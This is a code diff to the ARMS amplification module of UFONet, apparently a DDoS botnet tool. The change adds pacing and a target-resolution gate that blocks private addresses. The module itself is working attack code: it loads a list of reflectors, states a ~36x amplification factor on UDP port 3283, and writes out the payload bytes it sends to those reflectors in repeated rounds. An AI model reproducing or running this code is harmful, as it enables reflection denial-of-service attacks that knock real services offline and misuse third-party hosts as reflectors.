@@ -9,6 +9,7 @@ You should have received a copy of the GNU General Public License along
 with UFONet; if not, write to the Free Software Foundation, Inc., 51
 Franklin St, Fifth Floor, Boston, MA  02110-1301  USA
 """
+from core.mods._attack_common import AttackConfig, AttackError, resolve_target_ip
 from core._target import target_host_port
 import sys, random, socket
 from urllib.parse import urlparse
@@ -24,7 +25,8 @@ except ImportError:
 arms_file = "botnet/arms.txt"
 
 # UFONet Apple Remote Management Service Amplification (POLISH) - amp factor ~36x (UDP/3283)
-def polishize(ip, rounds):
+def polishize(ip, rounds, cfg=None):
+    cfg = cfg if cfg is not None else AttackConfig()
     n=0
     try:
         from core._botnet import load_botnet_file, warn_placeholders
@@ -37,6 +39,7 @@ def polishize(ip, rounds):
             return
         payload = b'\x00\x14\x00\x01\x00\x03'
         for x in range(int(rounds)):
+            cfg.pace()
             n += 1
             print("[Info] [AI] [POLISH] Wiping 'mirror' ["+str(n)+"] over the orchard! -> [SLOWING!]")
             for r in reflectors:
@@ -51,23 +54,13 @@ def polishize(ip, rounds):
         print("[Error] [AI] [POLISH] Failing to engage... -> Is still target online? -> [Checking!]")
 
 class ARMS(object):
-    def attacking(self, target, rounds):
+    def attacking(self, target, rounds, config=None):
+        cfg = config if config is not None else AttackConfig()
         print("[Info] [AI] ARMS Amplification (POLISH) is ready to fire: [", rounds, "mirrors ]")
         target = target_host_port(target)[0]
         try:
-            ip = socket.gethostbyname(target)
-        except Exception:
-            try:
-                import dns.resolver
-                r = dns.resolver.Resolver()
-                from core._dns_pool import random_resolvers; r.nameservers = random_resolvers(2)
-                url = urlparse(target)
-                a = r.resolve(url.netloc, "A")
-                for rd in a:
-                    ip = str(rd)
-            except Exception:
-                ip = target
-        if ip == "127.0.0.1" or ip == "localhost":
-            print("[Info] [AI] [POLISH] Targeting 'localhost' -> [OK!]\n")
+            ip = resolve_target_ip(target, allow_private=cfg.allow_private)
+        except AttackError as _gate:
+            print("[Error] [AI] [POLISH] " + str(_gate))
             return
-        polishize(ip, rounds)
+        polishize(ip, rounds, cfg)
